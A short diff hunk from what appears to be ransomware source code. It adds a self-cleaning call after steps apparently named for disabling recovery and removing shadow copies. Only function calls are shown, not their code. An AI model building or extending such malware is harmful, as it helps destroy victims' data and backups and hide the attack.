@@ -1043,6 +1043,7 @@ void entry() {
             }
 
             _kill_recovery();
+            _self_clean();
 _remove_shadows();
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 CloseHandle(hP_Threads[i]);
